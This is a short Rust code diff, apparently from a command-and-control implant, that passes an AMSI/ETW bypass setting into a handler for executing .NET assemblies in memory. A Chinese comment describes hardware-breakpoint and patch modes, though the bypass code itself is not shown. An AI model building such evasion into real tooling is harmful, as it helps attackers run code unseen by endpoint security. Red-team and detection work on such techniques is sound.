@@ -384,8 +384,12 @@ fn ps_import_response(message: &str) -> DispatchResult {
 ///   `[assembly_mem_file_id: u32][assembly_args: wstring]`
 ///
 /// The assembly PE bytes are retrieved from the in-memory file store.
+///
+/// `config` 只用来读取 AMSI/ETW 绕过模式：`hwbp` 会在执行线程上安装
+/// Dr0 / Dr1 硬件断点，`patch` 与 `none` 保持原有行为。
 pub(super) fn handle_assembly_inline_execute(
     payload: &[u8],
+    config: &SpecterConfig,
     mem_files: &mut MemFileStore,
 ) -> DispatchResult {
     let mut offset = 0;
@@ -462,6 +466,7 @@ pub(super) fn handle_assembly_inline_execute(
         &net_version,
         &assembly_data,
         &assembly_args,
+        config.amsi_etw_mode,
     );
 
     // Convert callbacks to dispatch responses
